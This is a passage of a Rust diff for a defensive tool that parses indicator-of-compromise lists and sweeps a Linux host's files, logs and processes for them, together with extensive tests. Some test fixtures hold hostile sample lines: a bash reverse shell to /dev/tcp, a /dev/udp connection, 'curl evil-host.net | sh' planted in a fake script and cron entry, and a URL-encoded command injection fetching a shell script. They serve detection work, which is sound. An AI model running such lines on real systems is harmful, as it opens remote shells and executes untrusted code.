-    let (sums, texts): (Vec<&Indicator>, Vec<&Indicator>) = list.iter().partition(|i| matches!(i.kind, Kind::Md5 | Kind::Sha1 | Kind::Sha256));
-    let search = Search {
-        root: &ctx.root,
-        which: [Kind::Md5, Kind::Sha1, Kind::Sha256].map(|k| sums.iter().any(|i| i.kind == k)),
-        sums: sums.into_iter().map(|i| (i.value.as_str(), i)).collect(),
-        texts: Texts::of(texts.into_iter().cloned().collect()),
-        homes: homes(&ctx.root),
-        missed: Mutex::default(),
-    };
-    if ctx.root.is_real() {
-        search.running(&mut s);
-    }
-    search.files(&mut s);
-    if !search.texts.list.is_empty() {
-        search.text(&want.source, &mut s);
-        if ctx.root.is_real() && ctx.have("journalctl") && ["/var/log/journal", "/run/log/journal"].iter().any(|d| !ctx.root.list(d).is_empty()) {
-            search.journal(&mut s);
+    let root = &ctx.root;
+    let homes = homes(root);
+    let theirs = names_of_packages(ctx, &list);
+    // the paths that are here, ~/x below every home
+    let mut in_texts: Vec<Indicator> = list.iter().filter(|i| !matches!(i.kind, Kind::Md5 | Kind::Sha1 | Kind::Sha256) && !(i.kind == Kind::Name && theirs.contains_key(&i.value.to_ascii_lowercase()))).cloned().collect();
+    for i in list.iter().filter(|i| i.kind == Kind::Path) {
+        let paths = match i.value.strip_prefix("~/") {
+            Some(r) => homes.iter().map(|h| format!("{}/{r}", shown(root, h))).collect(),
+            None => vec![i.value.clone()],
+        };
+        for p in paths.into_iter().filter(|p| std::fs::symlink_metadata(super::file::on_disk(root, p)).is_ok()) {
+            if let Some(pkg) = package_of(ctx, &p) {
+                s.matches.push(found(i, p, &format!("this path is here; the package {pkg} installed it, so texts that name it aren't listed"), Level::Review));
+                in_texts.retain(|x| x != i);
+            } else {
+                s.matches.push(found(i, p, "this path is here", Level::Alert));
+            }
         }
     }
+    // (~/x is /x there)
+    let short = |i: &Indicator| i.kind != Kind::Network && i.value.trim_start_matches('~').len() < 4;
+    for i in in_texts.extract_if(.., |i| short(i)) {
+        ordinary.insert(i.value, "in texts, as it is too short for that".into());
+    }
+    let sums: HashMap<&str, &Indicator> = list.iter().filter(|i| matches!(i.kind, Kind::Md5 | Kind::Sha1 | Kind::Sha256)).map(|i| (i.value.as_str(), i)).collect();
+    let (places, links) = places(root, &homes);
+    let mut search = Search {
+        root,
+        which: [Kind::Md5, Kind::Sha1, Kind::Sha256].map(|k| sums.values().any(|i| i.kind == k)),
+        sums,
+        names: list.iter().filter(|i| i.kind == Kind::Name).map(|i| (i.value.to_ascii_lowercase(), i)).collect(),
+        texts: Texts::of(in_texts),
+        homes,
+        places,
+        source: &source,
+        list: String::from_utf8_lossy(&source).into_owned(),
+        own: (0..3).filter_map(|fd| std::fs::metadata(format!("/proc/self/fd/{fd}")).ok()).filter(|m| m.is_file()).map(|m| (m.dev(), m.ino())).collect(),
+        ran: HashMap::new(),
+        missed: Mutex::default(),
+    };
+    for (p, at) in links.iter().filter(|_| !search.texts.list.is_empty()) {
+        if !at.as_ref().is_some_and(|at| search.covered(at, true)) {
+            Missed::one(&mut search.missed().links, || shown(root, p));
+        }
+    }
+    if root.is_real() {
+        search.ran = search.running(&mut s);
+    }
+    search.files(&mut s, &|i, p| {
+        let pkg = theirs.contains_key(&i.value.to_ascii_lowercase()).then(|| package_of(ctx, &p)).flatten();
+        let whose = pkg.map_or(String::new(), |pkg| format!("; the package {pkg} installed it, so texts that name it aren't listed"));
+        found(i, p, &format!("a file with this name{whose}"), Level::Review)
+    });
+    if !search.texts.list.is_empty() && root.is_real() && ctx.have("journalctl") && ["/var/log/journal", "/run/log/journal"].iter().any(|d| !root.list(d).is_empty()) {
+        search.journal(&mut s);
+    }
+    for (name, pkg) in &theirs {
+        if let Some(i) = search.names.get(name).filter(|i| !s.matches.iter().any(|m| m.indicator == ***i)) {
+            ordinary.insert(i.value.clone(), format!("in texts, as the package {pkg} has a file of this name: give the whole path to look for one"));
+        }
+    }
+    s.not_looked_for = ordinary.into_iter().collect();
     s.left_out = search.missed.into_inner().unwrap_or_else(|e| e.into_inner()).told();
     s.matches.sort_by(|a, b| a.level.cmp(&b.level).then_with(|| a.indicator.cmp(&b.indicator)).then_with(|| a.place.cmp(&b.place)));
     s.matches.dedup();
@@ -1286,7 +1982,6 @@ pub fn sweep(ctx: &Ctx, mut want: Wanted) -> Sweep {
         s.left_out.push(format!("the rest of {} finds: the first {FINDS} are listed", s.matches.len()));
         s.matches.truncate(FINDS);
     }
-    s.indicators = list;
     s
 }
 
@@ -1312,8 +2007,18 @@ mod tests {
             assert!(n.may_be_in(l.as_bytes()) && !n.in_line(l).is_empty(), "{l}");
         }
         assert!(!n.may_be_in(b"203.0.113.8 evil host /etc/x.d") && !n.may_be_in(b""));
+        // one alone, wherever it stands
+        let one = texts("Evil-Host.net");
+        assert!(one.step == 8 && n.step == 1);
+        for i in 0..20 {
+            let l = format!("{}evil-host.net x evil-HOST.net", " ".repeat(i));
+            assert_eq!(one.all_in(l.as_bytes()).collect::<Vec<_>>(), [(0, i, i + 13), (0, i + 16, i + 29)]);
+        }
         // these can be written in many ways
-        assert!(texts("203.0.113.0/24").may_be_in(b"") && texts("2001:db8::9").may_be_in(b""));
+        for (t, l) in [("203.0.113.0/24", "x203.0.113.7:80"), ("203.0.0.0/13", "203.7.1.1"), ("2001:db8::9", "[2001:0DB8:0:0::0009]:443"), ("2001:db8::/32", "2001:DB8:1::"), ("10.64.0.0/10", "to 10.65.0.1")] {
+            assert!(texts(t).may_be_in(l.as_bytes()), "{t}");
+            assert!(texts(t).may_be_in(b"20.30.112.1 201:db8::9") == (t == "10.64.0.0/10"), "{t}");
+        }
     }
 
     /// A list of thousands that start and end alike, on a line made of nothing but them: every one is found,
@@ -1436,6 +2141,57 @@ mod tests {
             ("/dev/shm/.k/kswapd0", &[(P, "/dev/shm/.k/kswapd0")]),
             ("/etc/cron.d/x:3:* * * * * root curl 203.0.113.9/a", &[(Ip, "203.0.113.9"), (U, "203.0.113.9/a"), (P, "/etc/cron.d/x")]),
             ("/etc/ld.so.preload names /usr/lib/evil.so", &[(P, "/etc/ld.so.preload"), (P, "/usr/lib/evil.so")]),
+            // a first part of one letter, or one that programs use too; everything below a site
+            ("C2 server: t.evil-host.net and s.evil.top", &[(D, "s.evil.top"), (D, "t.evil-host.net")]),
+            ("domain,c.evil-host.net,C2", &[(D, "c.evil-host.net")]),
+            ("net.evil-host.com", &[(D, "net.evil-host.com")]),
+            ("java.evil-host.com:443 answers", &[(D, "java.evil-host.com")]),
+            ("it asks *.evil-host.net and .evil-host.com", &[(D, "evil-host.com"), (D, "evil-host.net")]),
+            ("x.com", &[(D, "x.com")]),
+            ("Evil-Host.Com", &[(D, "evil-host.com")]),
+            // a shell's own connection
+            ("bash -i >&/dev/tcp/203.0.113.77/443 0>&1", &[(Ip, "203.0.113.77")]),
+            ("exec 3<>/dev/udp/evil-host.net/53", &[(D, "evil-host.net")]),
+            // in a pattern, a table, a list, and behind a label
+            ("[domain-name:value = 'evil-bank.sbs' AND ipv4-addr:value = \"5.2.3.4\"]", &[(Ip, "5.2.3.4"), (D, "evil-bank.sbs")]),
+            ("evil-bank.sbs,domain,C2", &[(D, "evil-bank.sbs")]),
+            ("7,5.2.3.4,ip", &[(Ip, "5.2.3.4")]),
+            ("| evil-bank.live | C2 server | 5.2.3.4 |", &[(Ip, "5.2.3.4"), (D, "evil-bank.live")]),
+            ("5.2.3.4|443", &[(Ip, "5.2.3.4")]),
+            ("Domains: evil.live, evil.host; evil.run", &[(D, "evil.host"), (D, "evil.live"), (D, "evil.run")]),
+            ("it talks to the domain evil.live or ip=5.2.3.4", &[(Ip, "5.2.3.4"), (D, "evil.live")]),
+            ("Dropped by release 203[.]0[.]113[.]9", &[(Ip, "203.0.113.9")]),
+            ("File: payload.dat, made on Monday", &[(N, "payload.dat")]),
+            ("evil.service", &[(N, "evil.service")]),
+            // notes, ports and checksums behind it
+            ("evil-host[.]com[1] and 203.0.113[.]9[2][a], hxxp://evil-host2[.]com/a[3].", &[(Ip, "203.0.113.9"), (D, "evil-host.com"), (D, "evil-host2.com"), (U, "http://evil-host2.com/a")]),
+            ("at 203.0.113.9:4444-4450 or 203.0.113.8:https", &[(Ip, "203.0.113.8"), (Ip, "203.0.113.9")]),
+            ("203.0.113.9/80", &[(Ip, "203.0.113.9"), (U, "203.0.113.9/80")]),
+            ("evil[.]example:https", &[(D, "evil.example")]),
+            ("evil.example:443:tcp", &[(D, "evil.example")]),
+            ("payload.elf:9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08", &[(Sha256, "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08"), (N, "payload.elf")]),
+            ("C2:2001:db8::9", &[(Ip, v6)]),
+            ("evil.example=203.0.113.9", &[(Ip, "203.0.113.9"), (D, "evil.example")]),
+            // as Markdown and JSON write it
+            ("evil\\[.\\]host-bad\\[.\\]com and hxxp\\[:\\]//evil2\\[.\\]com/a", &[(D, "evil.host-bad.com"), (D, "evil2.com"), (U, "http://evil2.com/a")]),
+            ("{\"text\":\"C2 at evil-host.com\\n203.0.113.8\\nevil-host\\u002einfo\"}", &[(Ip, "203.0.113.8"), (D, "evil-host.com"), (D, "evil-host.info")]),
+            ("\"C:\\Temp\\nc.exe\"", &[(N, "nc.exe")]),
+            ("at 2001:db8[::]9 and hxxp://[2001:db8:1[::]9]/x", &[(Ip, "2001:db8:1::9"), (Ip, v6), (U, "http://[2001:db8:1::9]/x")]),
+            // ranges, and what stands in front or behind
+            ("from 203.0.113.1-203.0.113.50 or 198.51.100.7-9", &[(Ip, "198.51.100.7"), (Ip, "203.0.113.1"), (Ip, "203.0.113.50")]),
+            ("-evil.example \u{2192}evil.top #203.0.113.9 evil.run- **evil.live**", &[(Ip, "203.0.113.9"), (D, "evil.example"), (D, "evil.top")]),
+            ("then ./stage2.sh and ../x/kinsing ran", &[(N, "kinsing"), (N, "stage2.sh")]),
+            ("payload/drop.sh", &[(N, "drop.sh")]),
+            // letters of its own, and files for many machines
+            ("bücher-bad.com", &[(D, "bücher-bad.com")]),
+            ("it drops mirai.x86, sora.arm7 and bins.mips next to libymv.so.3", &[(N, "bins.mips"), (N, "libymv.so.3"), (N, "mirai.x86"), (N, "sora.arm7")]),
+            // directories, homes and spaces
+            ("in /dev/shm/.evil/ and /tmp/.X11/", &[(P, "/dev/shm/.evil"), (P, "/tmp/.X11")]),
+            ("~/.config/htop/defunct, $HOME/.x/a and ${HOME}/b", &[(P, "~/.config/htop/defunct"), (P, "~/.x/a"), (P, "~/b")]),
+            ("the dropper '/tmp/my evil.sh' ran", &[(P, "/tmp/my"), (P, "/tmp/my evil.sh"), (N, "evil.sh")]),
+            ("then /tmp/my\\ evil.sh ran", &[(P, "/tmp/my evil.sh")]),
+            ("'/bin/sh -c /tmp/x.sh'", &[(P, "/tmp/x.sh")]),
+            ("/evilx.elf", &[(P, "/evilx.elf")]),
         ];
         assert!(table.len() >= 60);
         for (t, want) in table {
@@ -1443,7 +2199,7 @@ mod tests {
         }
         // the text of the review that brought this up
         let got = ind("The dropper runs curl hxxp://evil[.]example/a > /dev/null, writes to /dev/tcp/203.0.113.9/443 with /bin/bash and adds a user to /etc/passwd. C2: panel[.]example-bad[.]com/gate.php and panel2.example-bad.com:8443");
-        assert_eq!(got.iter().map(|(_, v)| v.as_str()).collect::<Vec<_>>(), ["evil.example", "panel.example-bad.com", "panel2.example-bad.com", "http://evil.example/a", "panel.example-bad.com/gate.php"]);
+        assert_eq!(got.iter().map(|(_, v)| v.as_str()).collect::<Vec<_>>(), ["203.0.113.9", "evil.example", "panel.example-bad.com", "panel2.example-bad.com", "http://evil.example/a", "panel.example-bad.com/gate.php"]);
     }
 
     /// Words of every text about a system, in a sentence as they stand in one: none of them is looked for.
@@ -1455,11 +2211,11 @@ mod tests {
             // versions, dates, numbers
             "1.2.3", "v1.2.3.4", "version 4.3.2.100", "version=4.3.2.101", "CIS 6.3.3.8", "5.4.1.3", "6.8.0-45-generic", "24.04.1", "OpenSSH_9.6p1", "HTTP/1.1", "T1059.004", "CVE-2024-3094", "2026-12-24", "24.12.2026", "12/24/2026", "10:30:45.123", "2026-12-24T10:00:00Z", "3.14", "1,234.56", "52:54:00:12:34:56", "50:01:43:80:12:0f:ab:cd", "d41d8cd98f00b204e9800998ecf8427e", "deadbeef",
             // files, settings and units of every system
-            "/etc/passwd", "/etc/shadow", "/etc/hosts", "/etc/resolv.conf", "/etc/crontab", "/etc/ssh/sshd_config", "/bin/bash", "/bin/sh", "/usr/bin/env", "/usr/bin/curl", "/usr/sbin/sshd", "/dev/null", "/dev/tcp", "/dev/tcp/203.0.113.9/443", "/dev/urandom", "/dev/sda1", "/dev/ttyS0", "/proc/self/exe", "/proc/1/maps", "/sys/kernel/security", "/var/log/auth.log", "/root/.ssh/authorized_keys", "/home/al/.bashrc", "/tmp/*.sh", "/home/$USER/.cache", "/etc/", "/usr/bin/", "/usr/local", "/var/log", "/etc/systemd/system", "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
+            "/etc/passwd", "/etc/shadow", "/etc/hosts", "/etc/resolv.conf", "/etc/crontab", "/etc/ssh/sshd_config", "/bin/bash", "/bin/sh", "/usr/bin/env", "/usr/bin/curl", "/usr/sbin/sshd", "/dev/null", "/dev/tcp", "/dev/tcp/$IP/443", "/dev/urandom", "/dev/sda1", "/dev/ttyS0", "/proc/self/exe", "/proc/1/maps", "/sys/kernel/security", "/var/log/auth.log", "/root/.ssh/authorized_keys", "/home/al/.bashrc", "/tmp/*.sh", "/home/$USER/.cache", "/etc/", "/usr/bin/", "/usr/local", "/var/log", "/etc/systemd/system", "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
             "resolv.conf", "nginx.conf", "auth.log", "sshd_config", "authorized_keys", "libc.so.6", "libc.so", "pam_unix.so", "README.md", "DEPLOY.md#audit-trail", "rc.local", "docker-compose.yml", "package.json", "index.php", "setup.py", "robots.txt", "main.py:42", "ld.so.cache", ".bashrc",
             "sshd.service", "systemd-logind.service", "apt-daily.timer", "docker.socket", "multi-user.target", "-.mount", "user.slice", "session-3.scope",
             // packages and settings of the kernel
-            "openssl-3.0.2-0ubuntu1.15", "linux-image-6.8.0-45-generic", "openssh-server-8.7p1-38.el9_4.1.x86_64", "openssh-server-8.7p1-38.el9.x86_64.rpm", "coreutils_9.4-3ubuntu6_amd64.deb", "python3.12", "libssl3t64", "vm.swappiness", "net.ipv4.ip_forward", "kernel.randomize_va_space",
+            "openssl-3.0.2-0ubuntu1.15", "linux-image-6.8.0-45-generic", "openssh-server-8.7p1-38.el9_4.1.x86_64", "openssh-server-8.7p1-38.el9.x86_64.rpm", "120.0.1.4-2.el9", "Python 3.*", "5.4.0.1-42", "coreutils_9.4-3ubuntu6_amd64.deb", "python3.12", "libssl3t64", "vm.swappiness", "net.ipv4.ip_forward", "kernel.randomize_va_space",
             // addresses of every machine, and sites that texts link to
             "127.0.0.1", "0.0.0.0", "255.255.255.0", "224.0.0.251", "169.254.169.254", "127.0.0.0/8", "10.0.0.0/8", "192.168.0.0/16", "0.0.0.0/0", "::1", "::", "fe80::1", "http://localhost:8080/", "http://127.0.0.1/x", "file:///etc/passwd", "github.com", "https://attack.mitre.org/techniques/T1059", "https://nvd.nist.gov/vuln", "www.kernel.org", "example.com",
         ];
@@ -1469,8 +2225,43 @@ mod tests {
             assert_eq!(ind(&t), [], "{w}");
         }
         // what looks like one and isn't looked for is named, with the reason
-        let left = parse("sshd.service, /etc/passwd, 169.254.169.254, /tmp/*.sh, github.com, d41d8cd98f00b204e9800998ecf8427e, 6.3.3.8, pids.events").ordinary;
+        let left = parse("it has sshd.service, /etc/passwd, 169.254.169.254, /tmp/*.sh, github.com, d41d8cd98f00b204e9800998ecf8427e, 6.3.3.8, pids.events").ordinary;
         assert_eq!(left.len(), 8, "{left:?}");
+        for (t, w, why) in [
+            ("as org.apache.logging.net does", "org.apache.logging.net", MAYBE_A_SITE),
+            ("then x.com came", "x.com", MAYBE_A_SITE),
+            ("see log.info in main", "log.info", MAYBE_A_SITE),
+            ("the names of bücher.com and", "bücher.com", NOT_ASCII),
+            ("write to bo@evil.example or", "bo@evil.example", A_MAIL),
+            ("the unit getty@tty1.service is", "getty@tty1.service", A_UNIT),
+            ("options /S and", "/S", SHORT),
+            ("echo > /dev/tcp/$IP/443", "/dev/tcp/$IP/443", PATTERN),
+            ("in a::b it", "a::b", NOBODY_S),
+            ("see evil[.]12 there", "evil.12", NOTHING),
+            ("kinsing", "kinsing", NOTHING),
+            ("find /tmp/kdev* there", "/tmp/kdev*", PATTERN),
+            ("a loader in std.run:main of", "std.run", MAYBE_A_SITE),
+            ("for index.php,name,x", "index.php", MANY_HAVE_IT),
+            ("all of 203.0.113.* there", "203.0.113.*", A_RANGE),
+            ("then tools/run.sh came", "tools/run.sh", RELATIVE),
+            ("# the old one: 203.0.113.9", "203.0.113.9", COMMENT),
+        ] {
+            let p = parse(t);
+            assert_eq!(p.ordinary.iter().map(|(w, why)| (w.as_str(), why.as_str())).collect::<Vec<_>>(), [(w, why)], "{t}");
+            assert!(p.list.is_empty(), "{t}: {:?}", p.list);
+        }
+        assert!(parse("# 203.0.113.9\n203.0.113.9").ordinary.is_empty());
+        assert_eq!(parse(&"/x".repeat(LONGEST)).ordinary.values().collect::<Vec<_>>(), [TOO_LONG]);
+        // what somebody typed and nothing else is looked for, unless it is on every system
+        for t in ["github.com", "index.php", "www.kernel.org", "nginx.conf", "pids.events", "1.2.3.4"] {
+            let p = typed(&[t, "203.0.113.9"]);
+            assert!(p.list.len() == 2 && p.ordinary.is_empty(), "{t}: {p:?}");
+        }
+        assert_eq!(typed(&["/etc/passwd"]).ordinary["/etc/passwd"], EVERYWHERE);
+        // each word behind `path` is one path
+        let p = typed(&["path", "/tmp/my evil.sh", "/x", "/tmp/a*", "/opt/evil/", "/", "/etc/passwd", "stage2.elf"]);
+        assert_eq!(p.list.iter().map(|i| i.value.as_str()).collect::<Vec<_>>(), ["/opt/evil", "/tmp/a*", "/tmp/my evil.sh", "/x", "stage2.elf"]);
+        assert_eq!(p.ordinary.keys().collect::<Vec<_>>(), ["/", "/etc/passwd"]);
         assert_eq!(parse(&"0a".repeat(64)).ordinary.values().collect::<Vec<_>>(), [OTHER_SUM]);
         assert!(left["sshd.service"].contains("path of its file") && left["/etc/passwd"] == EVERYWHERE);
     }
@@ -1504,7 +2295,7 @@ mod tests {
         put("/etc/hosts", b"127.0.0.1 localhost\n203.0.113.9 update.example\n");
         put("/root/.bash_history", b"curl http://evil.example/x\n");
         put("/var/log/auth.log", b"Failed password from 203.0.113.9 port 1\nFailed password from 203.0.113.9 port 2\n");
-        put("/var/log/bin", b"\0\x01 203.0.113.9");
+        put("/var/log/bin", b"\x7fELF\x02\0\x01 203.0.113.9");
         let ctx = Ctx::fake(root.clone(), Family::Debian, &[]);
         let s = sweep(&ctx, parse("9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08 098f6bcd4621d373cade4e832627b4f6 203.0.113.9 evil.example"));
         let _ = std::fs::remove_dir_all(&root.0);
@@ -1614,7 +2405,7 @@ mod tests {
         let s = sweep(&Ctx::fake(root.clone(), Family::Other, &[]), parse(&format!("{TEST} 203.0.113.9")));
         let _ = std::fs::remove_dir_all(&root.0);
         assert!(s.left_out.is_empty() && s.matches.is_empty(), "{:?}", s.left_out);
-        assert_eq!(s.answer(), ["0 found; looked at 2 files, 1 configurations, start-up entries, histories, logs (compressed logs aren't read)"]);
+        assert_eq!(s.answer(), ["0 found; looked at 2 files (in /usr/bin, /etc, right in /), 1 configurations, start-up entries, histories, logs (in /etc; compressed logs aren't read)"]);
     }
 
     /// One byte that is no letter in a name, or in the name of a directory above, hides nothing.
@@ -1685,20 +2476,148 @@ mod tests {
         assert!((0..50_000).all(|k| own_search(&lines[k..], "", &mut fuel) == 1) && fuel == 0);
     }
 
-    /// What a package of this machine installed is no sign of anybody, and is named instead of looked for.
+    /// What a package installed here is a find with the package's name, as a package can be an intruder's; only
+    /// the texts aren't searched for it. By any of its names, and not by a link beside it.
     #[test]
-    fn what_packages_brought_is_left_out() {
+    fn what_packages_brought_is_a_find_to_review() {
         let (root, put) = tree("packages");
-        put("/var/lib/dpkg/info/coreutils.list", b"/usr/bin/ls\n/usr/bin/tac\n/usr/share/x/helper.sh\n");
-        put("/usr/bin/tac", b"x");
-        put("/usr/bin/kworkerd", b"x");
-        put("/opt/a/helper.sh", b"x");
-        put("/opt/a/stage2.sh", b"x");
-        let s = sweep(&Ctx::fake(root.clone(), Family::Debian, &[]), parse("/bin/tac /usr/bin/kworkerd helper.sh stage2.sh"));
+        put("/var/lib/dpkg/info/coreutils.list", b"/usr/bin/ls\n/usr/bin/tac\n/usr/share/x/helper.sh\n/usr/src/x/other.sh\n");
+        put("/var/lib/dpkg/info/evil-agent.list", b"/opt/evil-agent/run.bin\n");
+        put("/etc/x.conf", b"run /sbin/tac, helper.sh, run.bin and other.sh\nstart /opt/a/stage2.sh\n");
+        for p in ["/usr/bin/tac", "/usr/bin/kworkerd", "/usr/share/x/helper.sh", "/opt/a/helper.sh", "/opt/a/stage2.sh", "/opt/evil-agent/run.bin"] {
+            put(p, b"x");
+        }
+        // (Fedora 42 and Arch have one directory for both)
+        std::os::unix::fs::symlink("bin", root.p("/usr/sbin")).unwrap();
+        std::os::unix::fs::symlink("usr/bin", root.p("/sbin")).unwrap();
+        std::os::unix::fs::symlink("tac", root.p("/usr/bin/kdevtmp")).unwrap();
+        let s = sweep(&Ctx::fake(root.clone(), Family::Debian, &[]), typed(&["path", "/sbin/tac", "/usr/bin/kworkerd", "/usr/bin/kdevtmp", "/opt/evil-agent/run.bin", "helper.sh", "stage2.sh", "run.bin", "other.sh"]));
         let _ = std::fs::remove_dir_all(&root.0);
-        assert_eq!(places(&s), ["/opt/a/stage2.sh", "/usr/bin/kworkerd"]);
-        assert_eq!(s.not_looked_for.iter().map(|(w, _)| w.as_str()).collect::<Vec<_>>(), ["/bin/tac", "helper.sh"]);
-        assert!(s.answer()[0].starts_with("not looked for: ") && s.answer()[0].contains("coreutils"), "{:?}", s.answer());
+        let m: Vec<(&str, Level, bool)> = s.matches.iter().map(|m| (m.place.as_str(), m.level, m.what.contains("; the package "))).collect();
+        assert_eq!(m, [
+            ("/usr/bin/kdevtmp", Level::Alert, false), ("/usr/bin/kworkerd", Level::Alert, false), ("/etc/x.conf:2", Level::Alert, false),
+            ("/opt/evil-agent/run.bin", Level::Review, true), ("/sbin/tac", Level::Review, true), ("/opt/a/helper.sh", Level::Review, false), ("/usr/share/x/helper.sh", Level::Review, true), ("/opt/evil-agent/run.bin", Level::Review, true), ("/opt/a/stage2.sh", Level::Review, false),
+        ]);
+        assert!(s.matches[3].what.starts_with("this path is here; the package evil-agent installed it"));
+        assert_eq!(s.not_looked_for.iter().map(|(w, _)| w.as_str()).collect::<Vec<_>>(), ["other.sh"]);
+        assert!(s.answer()[0].starts_with("not looked for: other.sh (in texts, as the package coreutils"), "{:?}", s.answer());
+    }
+
+    /// Every place where a program, a library or a module can be is searched, and named.
+    #[test]
+    fn libraries_modules_and_the_rest() {
+        let (root, put) = tree("everywhere");
+        let at = ["/evilx.elf", "/usr/games/evilx.elf", "/usr/lib/modules/6.1.0/kernel/drivers/evilx.elf", "/usr/lib/systemd/evilx.elf", "/usr/lib/x86_64-linux-gnu/security/evilx.elf", "/usr/lib64/evilx.elf", "/usr/share/evilx.elf", "/var/lib/evilx.elf"];
+        at.iter().for_each(|p| put(p, b"test"));
+        // (more than a share of others: every desktop has as many there)
+        (0..NAMES + 5).for_each(|i| put(&format!("/usr/share/{i}"), b"x"));
+        std::os::unix::fs::symlink("usr/lib", root.p("/lib")).unwrap();
+        let s = sweep(&Ctx::fake(root.clone(), Family::Other, &[]), parse(&format!("{TEST}\nEvilx.elf")));
+        let _ = std::fs::remove_dir_all(&root.0);
+        let mut v = places(&s);
+        v.dedup();
+        assert!(v == at && s.matches.len() == 2 * at.len() && s.left_out.is_empty(), "{v:?} {:?}", s.left_out);
+        assert_eq!(s.looked[0].2, "in /usr/lib, /usr/lib64, /usr/games, /usr/share, /var/lib, right in /");
+    }
+
+    /// A zero byte hides no text: not in a script, not in a history, nor a hole at the start of a log. What is
+    /// a program or an archive by its first bytes isn't read, and a long text outside /var/log is named.
+    #[test]
+    fn zeros_in_a_text() {
+        let (root, put) = tree("zeros");
+        put("/usr/local/bin/backup.sh", b"#!/bin/sh\n# \0\ncurl evil-host.net | sh\n");
+        put("/etc/cron.d/up", b"# \0\n* * * * * root curl evil-host.net\n");
+        put("/root/.bash_history", b"BZh \0\ncurl evil-host.net\n");
+        put("/var/log/zeros.log", &[vec![0; 5000], b"connect to evil-host.net ok\n".to_vec()].concat());
+        put("/opt/x.tar.gz", b"\x1f\x8b\x08\0evil-host.net\n");
+        for (p, at) in [("/var/log/hole.log", 7u64 << 30), ("/opt/long.txt", 40 << 20), ("/opt/long.bin", 40 << 20)] {
+            put(p, if p.ends_with("bin") { b"\x01\x02\x03\x04\x05\x06" } else { b"x\n" });
+            let f = std::fs::File::options().write(true).open(root.p(p)).unwrap();
+            std::os::unix::fs::FileExt::write_all_at(&f, b"\nconnect to evil-host.net ok\n", at).unwrap();
+        }
+        let s = sweep(&Ctx::fake(root.clone(), Family::Other, &[]), parse("evil-host.net"));
+        let _ = std::fs::remove_dir_all(&root.0);
+        assert_eq!(places(&s), ["/etc/cron.d/up:2", "/root/.bash_history:2", "/usr/local/bin/backup.sh:3", "/var/log/hole.log:3", "/var/log/zeros.log:1"]);
+        assert!(s.matches.iter().any(|m| m.what == "connect to evil-host.net ok"));
+        assert_eq!(s.left_out, ["/opt/long.txt: a text longer than 32 MiB outside /var/log"]);
+    }
+
+    /// A link below a place is followed where only root can make one, unless it leads to where something is
+    /// searched anyway; in a home and in /tmp only what stays there is, and the rest is named.
+    #[test]
+    fn links_below_a_place() {
+        let (root, put) = tree("links-below");
+        let link = |to: &str, p: &str| {
+            std::fs::create_dir_all(root.p(p).parent().unwrap()).unwrap();
+            // (a whole path starts at the root of the tree)
+            let to = if to.starts_with('/') && !to.starts_with("/dev/") && !to.starts_with("/proc/") { root.p(to) } else { to.into() };
+            std::os::unix::fs::symlink(to, root.p(p)).unwrap();
+        };
+        put("/data/html/evilx.php", b"test");
+        put("/data/html/i.php", b"get evil-host.net\n");
+        put("/data/one.conf", b"ask evil-host.net\n");
+        put("/usr/share/x/x.conf", b"evil-host.net\n");
+        put("/data/secret", b"evil-host.net\n");
+        put("/home/bo/dotfiles/bashrc", b"curl evil-host.net\n");
+        put("/usr/src/linux/x.h", b"test");
+        put("/usr/lib/modules/6.1.0/x.ko", b"x");
+        put("/home/bo/dotfiles/x.service", b"ExecStart=/bin/curl evil-host.net\n");
+        link("../../../dotfiles/x.service", "/home/bo/.config/systemd/user/x.service");
+        link("/data/html", "/var/www/html");
+        link("..", "/data/html/up");
+        link("/data/html", "/opt/again");
+        link("../../data/one.conf", "/etc/x/one.conf");
+        link("/usr/share/x/x.conf", "/etc/x/x.conf");
+        link("../x/one.conf", "/etc/y/near.conf");
+        link("/dev/null", "/etc/x/null");
+        link("/proc/self/mounts", "/etc/mtab");
+        link("/usr", "/opt/usr");
+        link("/usr/src/linux", "/usr/lib/modules/6.1.0/build");
+        link("dotfiles/bashrc", "/home/bo/.bashrc");
+        link("/data/secret", "/home/al/.profile");
+        link("/data", "/home/al/data");
+        link("/usr/share/x", "/home/al/x");
+        link("/data/html", "/tmp/a");
+        let s = sweep(&Ctx::fake(root.clone(), Family::Other, &[]), parse(&format!("{TEST} evilx.php evil-host.net")));
+        let left = s.left_out.join("; ");
+        let _ = std::fs::remove_dir_all(&root.0);
+        assert_eq!(places(&s), ["/data/html/evilx.php", "/data/html/evilx.php", "/data/html/i.php:1", "/data/one.conf:1", "/data/secret:1", "/home/bo/dotfiles/bashrc:1", "/home/bo/dotfiles/x.service:1", "/usr/share/x/x.conf:1"]);
+        assert_eq!(left, "3 links in homes and temporary directories that aren't followed (the first: /tmp/a)");
+    }
+
+    /// What stands in front of a name in a log isn't part of it when it is an escape or a colour; a line with a
+    /// control character is searched like any other, in the journal as well.
+    #[test]
+    fn names_behind_escapes_and_colours() {
+        let t = texts("evil-pp.net 203.0.113.88");
+        let hit = |l: &str| t.in_line(&without_colours(l)).iter().map(|i| i.value.clone()).collect::<Vec<_>>();
+        for l in ["GET /ping?host=%3Bcurl%20http%3A%2F%2F203.0.113.88%2Fa.sh%7Csh", "a%0a203.0.113.88", "%3D203.0.113.88", "\\x22203.0.113.88\\x22", "\x1b[1;32m203.0.113.88\x1b[0m", "to 203.0.113.88 \x01 x"] {
+            assert_eq!(hit(l), ["203.0.113.88"], "{l:?}");
+        }
+        for l in ["u=http%3A%2F%2Fevil-pp.net%2Fa.sh", "%20evil-pp.net", "\\x20evil-pp.net", "\x1b[32mevil-pp.net\x1b[m", "\x1b[38:5:1mevil-pp.net", "to evil-pp.net \x01 x"] {
+            assert_eq!(hit(l), ["evil-pp.net"], "{l:?}");
+        }
+        for l in ["notevil-pp.net", "%zzevil-pp.net", "1203.0.113.88", "2F203.0.113.88", "\x1b[2Jnotevil-pp.net"] {
+            assert!(hit(l).is_empty(), "{l:?}");
+        }
+        assert!(JOURNAL.contains(&"-a"), "journalctl leaves such entries out otherwise");
+    }
+
+    /// ~/x is x below every home, and a path with a space or with nothing but / above it is one like others.
+    #[test]
+    fn paths_of_homes_and_with_spaces() {
+        let (root, put) = tree("homes");
